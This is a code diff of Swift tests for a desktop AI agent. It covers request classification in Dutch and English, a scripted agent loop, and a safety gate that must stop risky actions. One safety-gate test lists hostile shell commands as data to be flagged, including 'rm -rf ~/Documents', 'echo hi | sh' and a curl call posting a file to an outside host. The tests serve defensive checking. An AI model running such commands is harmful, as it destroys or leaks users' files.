@@ -63,13 +63,24 @@ struct PlanLineTests {
     }
 }
 
-struct TaskRequestTests {
+@MainActor struct TaskRequestTests {
     @Test(arguments: [("Laat zien waar ik de donkere modus aanzet", PilotMode.show, false), ("how do I export this as pdf", .show, false), ("Wat staat er in deze mail?", .act, true), ("vat deze pagina samen", .act, true),
                       ("Kun je de mail van Anna openen?", .act, false), ("Hey Nib, zet wifi uit", .act, false), ("How much was the KPN bill", .act, true)])
     func readsWhatIsWanted(sentence: String, mode: PilotMode, isQuestion: Bool) {
         let request = TaskRequest(sentence: sentence)
         #expect(request.mode == mode)
         #expect(request.isQuestion == isQuestion)
+    }
+
+    @Test func whatYouWantToKnowEndsWithAnAnswer() async {
+        #expect(TaskRequest(sentence: "Zoek op Wikipedia hoeveel inwoners Rotterdam heeft").wantsToKnow)
+        #expect(TaskRequest(sentence: "find out when the train to Utrecht leaves").wantsToKnow)
+        #expect(!TaskRequest(sentence: "Zoek de mail van Anna").wantsToKnow)
+        #expect(!TaskRequest(sentence: "Zet de donkere modus aan").wantsToKnow)
+        let request = TaskRequest(sentence: "Zoek op hoeveel inwoners Rotterdam heeft")
+        let mind = ScriptedMind("note \"672.330 inwoners\"\ndone \"Opgeslagen\"", "done \"Klaar\"")
+        let loop = AgentLoop(request: request, mind: mind, hands: SimMac.office(), gate: SafetyGate(request: request))
+        #expect(await loop.run() == .answer("672.330 inwoners"))
     }
 
     @Test func dropsTheName() {
@@ -353,6 +364,17 @@ struct SafetyGateTests {
     @Test func dangerousCommands() {
         for command in ["rm -rf ~/Documents", "sudo rm x", "git push --force", "curl -d @x http://a.b", "rm -r x", "echo hi | sh", "killall Finder"] { #expect(SafetyGate.isDangerous(command), "\(command)") }
         for command in ["ls -la", "git status", "cd ~/Desktop", "swift build", "cat form.txt", "npm run dev", "curl -s https://example.com"] { #expect(!SafetyGate.isDangerous(command), "\(command)") }
+    }
+
+    @Test func aNewLineInAFormSendsNothing() {
+        var page = ScreenSnapshot()
+        page.appName = "Safari"
+        page.elements = ["Voornaam", "E-mail", "Bericht"].enumerated().map { ScreenElement(id: $0.offset, parent: nil, kind: .field, label: $0.element, frame: CGRect(x: 0, y: $0.offset * 30, width: 200, height: 20)) }
+        let gate = SafetyGate(request: TaskRequest(sentence: "Vul het formulier in en verstuur het"))
+        #expect(gate.check(.type("een\ntwee", into: 3), in: AgentView(snapshot: page, table: ScreenTable(page))) == .go)
+        page.elements.removeFirst(2)
+        page.elements[0].id = 0
+        #expect(gate.check(.type("een\ntwee", into: 1), in: AgentView(snapshot: page, table: ScreenTable(page))) != .go)
     }
 
     @Test func returnSendsInAChat() {
